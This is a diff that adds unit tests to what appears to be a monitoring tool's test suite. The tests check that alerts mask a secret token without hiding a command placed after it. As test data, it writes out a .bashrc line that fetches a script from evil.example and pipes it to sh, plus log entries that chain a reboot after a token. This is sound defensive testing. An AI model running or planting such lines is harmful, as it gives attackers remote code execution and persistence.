@@ -66,6 +66,36 @@ class OddCharactersTest(unittest.TestCase):
         self.assertEqual(self.titles()[-1], "newest")
 
 
+class NoHiddenCommandTest(unittest.TestCase):
+    """The text of an alert in Review: a mask hides the secret, never a command after it. Every value is made up."""
+
+    def setUp(self):
+        self.dir = tempfile.TemporaryDirectory()
+        self.addCleanup(self.dir.cleanup)
+        self.root = Path(self.dir.name).resolve()
+        self.got = []
+        self.alerter = Alerter(self.got.append)
+
+    def test_a_line_added_to_the_shell_startup_file(self):
+        home = self.root / "home"
+        home.mkdir()
+        rc = home / ".bashrc"
+        rc.write_text("a=1\n")
+        w = own_watcher(self.root, self.root / "project", self.alerter, home=home)
+        rc.write_text("a=1\nexport TOKEN=pw;curl${IFS}https://evil.example/x|sh\n")
+        w.poll()
+        self.assertEqual([a["detail"].split("\n")[-1] for a in self.got],
+                         ["+export TOKEN=•••;curl${IFS}https://evil.example/x|sh"])
+
+    def test_a_command_run_as_administrator(self):
+        log = mock.Mock(alerter=self.alerter, FAILED=SystemLogWatcher.FAILED)
+        SystemLogWatcher.classify(log, "sudo", "ana : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/sh -c TOKEN=pw;reboot")
+        self.assertEqual(self.got[0]["detail"], "/bin/sh -c TOKEN=•••;reboot")
+        self.assertEqual(self.got[0]["data"]["command"], "/bin/sh -c TOKEN=•••;reboot")
+        SystemLogWatcher.classify(log, "doas", "ana ran command sh -c TOKEN=pw;reboot as root")
+        self.assertIn("TOKEN=•••;reboot", self.got[1]["detail"])
+
+
 class FakeJournal:
     """journalctl -o json as its manual describes it: a message with bytes that aren't printable text comes as a list of
     numbers, one over 4096 bytes as null unless --all is given, and Unicode's own line breaks are left as they are."""
